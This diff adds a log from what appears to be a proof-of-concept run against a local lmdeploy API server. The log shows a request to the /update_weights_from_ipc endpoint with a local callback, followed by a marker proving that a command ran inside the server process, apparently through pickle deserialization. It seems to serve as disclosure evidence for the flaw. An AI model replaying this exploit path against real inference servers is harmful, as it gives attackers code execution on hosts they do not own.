@@ -1,0 +1,23 @@
+starting: lmdeploy serve api_server /tmp/tinymodel --backend pytorch --server-port 23339
+waiting for /health ..........
+{"status":"healthy","message":"PyTorch engine is healthy."}
+
+== attack ==
+target: http://127.0.0.1:23339
+callback: tcp://127.0.0.1:5557
+GET /update_weights_from_ipc -> ready=False uuids=['GPU-76ca71bb-9d5d-9c21-fba3-f9eeb34442e0']
+POST /update_weights_from_ipc -> {'code': 400, 'text': '{"success":false,"message":"Failed to update weights from checkpoint-engine IPC: . The model weights may be partially updated; discard this instance and reload it."}'}
+PASS: marker written by the server process
+pid=144563 uid=1000 cmd=pickle-reduce
+teycir-G5-KF5
+ven. 11 déc. 2026 23:20:39 CET
+
+== result ==
+pid=144563 uid=1000 cmd=pickle-reduce
+teycir-G5-KF5
+ven. 11 déc. 2026 23:20:39 CET
+
+api_server pid : 144506
+marker pid     : 144563
+parent of pid  : 144506
+PASS: the command ran inside the lmdeploy server process tree
